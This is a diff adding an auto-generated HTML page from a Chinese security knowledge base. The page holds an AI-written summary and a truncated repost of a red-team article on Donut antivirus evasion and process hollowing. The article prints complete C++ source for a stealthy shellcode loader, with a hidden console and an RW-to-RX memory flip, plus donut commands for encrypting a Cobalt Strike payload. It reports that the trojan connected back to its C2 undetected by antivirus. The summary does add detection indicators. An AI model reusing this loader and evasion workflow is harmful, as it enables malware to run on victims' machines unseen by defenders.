@@ -1,0 +1,269 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Donut免杀与进程空心化技术分析 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>Donut免杀与进程空心化技术分析</h1>
+    <p style="color:#999;font-size:.9em;font-style:italic;margin-bottom:16px;">原标题：Donut免杀以及进程空心化分析</p>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-03-20
+ · 作者：YewKnight · <a href="https://xz.aliyun.com/news/91800" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">漏洞分析</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：无文件攻击、防御规避        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：本文并非针对某次真实攻击事件的分析，而是一篇典型的红队攻防技术文章，系统讲解两类终端对抗技术：其一，利用 Donut 工具将 CS（Cobalt Strike）等生成的 exe 载荷转换为加密 shellcode（bin 文件），配合自编写的 C++ 加载器（ClickLoader）实现木马免杀上线；其二，深入剖析进程空心化（Process Hollowing，对应 MITRE ATT&amp;CK T1055.012）的原理、实现与检测方法。文章原始标签“漏洞分析”并不准确，其核心主题为恶意载荷免杀与内存注入执行，属于主机安全领域的防御规避范畴；同时进程空心化与内存 shellcode 执行也是无文件（内存执行型）攻击的典型技术形态，被 APT 组织与红队广泛用于绕过杀软/EDR 检测。
+
+时间线（攻击链）：1）载荷准备：使用 donut.exe -i OpenCalc.exe -a 2 -o my_shellcode.bin -e 3 -x 1 将原始 exe 转换为强加密的 64 位 shellcode；2）投递执行：将 ClickLoader.exe 与 my_shellcode.bin 置于同一目录，目标机器运行加载器后读取 bin 文件，VirtualAlloc 申请 RW 内存 → RtlMoveMemory 拷贝载荷 → SecureZeroMemory 擦除堆内残留 → VirtualProtect 翻转为 RX 权限 → CreateThread 静默执行 shellcode；3）上线控制：木马立即回连 192.168.30.111 的 C2 完成上线，但后台仍可见加载进程；4）进阶隐蔽（进程空心化）：CreateProcessA 以 CREATE_SUSPENDED 挂起创建 svchost.exe → ZwUnmapViewOfSection 卸载原镜像 → VirtualAllocEx 在目标进程内分配 RWX 内存 → WriteProcessMemory 写入恶意 PE 头与各节 → SetThreadContext 将 Rax 指向恶意入口点 → ResumeThread 恢复线程，使恶意代码在合法进程上下文中执行。
+
+攻击原理：1）Donut 免杀：Donut 将 PE/.NET 程序集转换为位置无关 shellcode，-e 3 级别在内部使用随机名称与强对称加密算法，摧毁原文件的静态特征（哈希、字符串、签名），使杀软静态查杀失效；-x 1 仅退出当前线程以维持宿主进程存活。2）加载器免杀：采用 RW→RX 两段式内存权限切换，规避直接申请 RWX 这一高可疑行为；执行前擦除堆内载荷残留；通过链接器选项（/subsystem:windows /entry:mainCRTStartup）隐藏控制台窗口实现静默运行。3）进程空心化：掏空合法进程（svchost.exe）内存空间并替换为恶意 PE，恶意代码运行于合法进程上下文与内存中，可绕过基于文件扫描与基于恶意进程名的安全检测。
+
+攻击详情：文章给出 ClickLoader.cpp 完整代码与进程空心化全流程代码；包含通过 __readgsqword(0x60) 获取 PEB 并遍历 InMemoryOrderModuleList 定位 ntdll.dll 基址的脚本（用于突破 API 封锁）；使用 x64dbg 在 CreateProcessA 与 ZwUnmapViewOfSection 处下断点动态验证，观察到 svchost.exe 基址 00007FF6DD620000 处内存被清零，确认空心化成功；使用火绒对生成的木马文件进行安全审查，结果显示“均为安全，未查出木马”，验证免杀效果；文中还讨论了目标进程选择策略（选择常见、不易引起怀疑或具备所需权限的进程）。
+
+攻击特征（检测指标）：1）行为特征：挂起式创建合法进程（CREATE_SUSPENDED）、对合法进程调用 ZwUnmapViewOfSection 卸载镜像、跨进程 RWX 内存分配（VirtualAllocEx）、线程上下文入口点篡改（Rax/Eax 指向非原始入口）、RW→RX 权限翻转、堆内存载荷擦除（SecureZeroMemory）；2）进程侧异常：合法进程出现异常内存使用、进程内存代码与磁盘镜像不匹配、意外网络连接、异常系统调用；3）检测手段：行为分析（持续监控进程行为基线）与内存取证（比对内存与磁盘代码一致性），但均资源消耗较大且需专业工具与知识；4）关联 MITRE ATT&amp;CK：T1055.012（Process Hollowing）、T1027（混淆文件与信息）；5）局限性：当前加载器在目标机器后台仍存在可见进程，暴露性较高，作者计划后续通过进程注入将 shellcode 注入合法进程内部执行以进一步优化隐蔽性。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T22:39:00</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <p style="margin-bottom:10px;color:#666;font-size:.9em;"><strong>英文原标题：</strong>Donut免杀以及进程空心化分析</p>
+    <div class="analysis" style="white-space:pre-wrap;">Donut配合shellcode加载器实现免杀
+其实Dount配合加载器实现免杀的方式和加载器加载bin文件的方式实现免杀的思路相同，但是使用dount之后，我们可以自定义的去写出我们想要的bin文件，比如cs生成的payload(exe)格式。通过donut将其转换为一个加密的bin文件，能够在一定程度上去绕过杀软的检测。
+dount使用方法：
+-i &lt;路径&gt; (Input)：指定你需要转换的原始文件。
+
+-a &lt;架构&gt; (Architecture)：控制生成的 Shellcode 位数。在现代 64 位系统对抗中，务必使用 -a 2 生成纯 amd64 载荷，以确保与你的 64 位 C++ 加载器完全匹配。如果需要兼容 32 位和 64 位，可以使用 -a 3（默认值）。
+
+-o &lt;文件名&gt; (Output)：自定义输出的 .bin 文件名称。如果不加此参数，Donut 会默认生成一个名为 loader.bin 的文件。
+
+-e &lt;等级&gt; (Entropy)：控制载荷的加密与混淆强度。实战中强烈推荐使用 -e 3。这会让 Donut 在内部使用随机名称和强对称加密算法对你的载荷进行加密，能极大程度摧毁原文件的静态特征。
+
+-x &lt;动作&gt; (Exit Behavior)：控制载荷运行结束后的退出行为。推荐使用 -x 1（仅退出当前线程），这样当目标程序执行完毕后，你的宿主加载器程序不会跟着一起自杀，非常适合维持进程存活。
+首先要准备一个exe程序，输入以下命令：
+.\donut.exe -i OpenCalc.exe -a 2 -o my_shellcode.bin
+木马免杀实现：
+ClickLoader.cpp该代码点击，立即执行my_shellcode.bin文件，来实现木马免杀上线：
+#include &lt;windows.h&gt;
+#include &lt;stdio.h&gt;
+#include &lt;stdlib.h&gt;
+
+// 核心指令：强制隐藏编译后程序的黑色控制台窗口
+#pragma comment(linker, &#34;/subsystem:\&#34;windows\&#34; /entry:\&#34;mainCRTStartup\&#34;&#34;)
+
+int main() {
+    // 1. 硬编码你要加载的 Shellcode 文件名
+    const char* target_file = &#34;my_shellcode.bin&#34;;
+
+    // 2. 尝试打开同目录下的 bin 文件
+    FILE *fp = fopen(target_file, &#34;rb&#34;);
+    if (!fp) {
+        // 如果文件不存在，直接静默退出，不产生任何弹窗报错
+        return 1;
+    }
+
+    fseek(fp, 0, SEEK_END);
+    long file_size = ftell(fp);
+    fseek(fp, 0, SEEK_SET);
+
+    if (file_size &lt;= 0) {
+        fclose(fp);
+        return 1;
+    }
+
+    unsigned char *shellcode = (unsigned char *)malloc(file_size);
+    if (!shellcode) {
+        fclose(fp);
+        return 1;
+    }
+
+    fread(shellcode, 1, file_size, fp);
+    fclose(fp);
+
+    // 3. 隐蔽申请 RW (读写) 权限的内存
+    LPVOID exec_mem = VirtualAlloc(NULL, file_size, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+    if (!exec_mem) {
+        free(shellcode);
+        return 1;
+    }
+
+    // 4. 数据灌入并安全清除堆内存中的残留载荷
+    RtlMoveMemory(exec_mem, shellcode, file_size);
+    SecureZeroMemory(shellcode, file_size);
+    free(shellcode);
+
+    // 5. 权限翻转：RW 切换至 RX (可读可执行)
+    DWORD old_protect;
+    VirtualProtect(exec_mem, file_size, PAGE_EXECUTE_READ, &amp;old_protect);
+
+    // 6. 执行流移交：创建本地线程静默触发载荷
+    HANDLE hThread = CreateThread(NULL, 0, (LPTHREAD_START_ROUTINE)exec_mem, NULL, 0, NULL);
+    if (hThread) {
+        WaitForSingleObject(hThread, INFINITE);
+        CloseHandle(hThread);
+    }
+
+    VirtualFree(exec_mem, 0, MEM_RELEASE);
+
+    return 0;
+}
+我们在同一文件夹下放置my_shellcode.bin文件，启动ClickLoader.exe即可自动执行my_shellcode.bin文件
+此时只有192.168.30.111，我们在目标机器下执行ClickLoader.exe
+执行后，木马立马上线。我们查看目标机器进程：
+此时还是能够看到后台加载进程，存在一定的明显性，我们将在后期的学习中不断地进行更新和优化。我们使用火绒对我们的木马文件进行安全审查：
+均为安全，未查出木马。
+未来方向：
+通过进程注入来实现木马免杀，就是将Shellcode注入到合法进程内部执行。
+参考文章：
+https://attack.mitre.org/techniques/T1055/012/
+进程空心化 (Process Hollowing)
+进程空心化，攻击者利用该技术将恶意代码植入到计算机系统上运行的合法进程中。这种技术通常用于绕过安全措施，获取对系统的未经授权的访问权限。进程空心化指的是掏空合法进程的内存空间并将其替换为恶意代码的方法。
+理解过程空心化
+进程空心化是一种设计多个步骤的复杂技术。第一步是选择目标进程，通常是系统上运行的合法进程。攻击者随后挂起目标进程并掏空其内存空间，从而有效地创建一个空壳，并在其插入恶意代码。
+如何选择目标
+目标进程的选择是进程空心化技术中的关键步骤。攻击者通常会选择系统中常见的、不易引起怀疑的进程。攻击者通常选择常见的、不易引起怀疑的进程。例如，攻击者可能会选择与常用应用程序关联的进程。
+攻击者也可能选择具有执行所需恶意活动所需权限的进程。例如，如果攻击者想要修改系统设置，他们可能会选择具有管理员权限的进程。
+内存空心化
+进程空心化技术的下一步是掏空目标进程
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
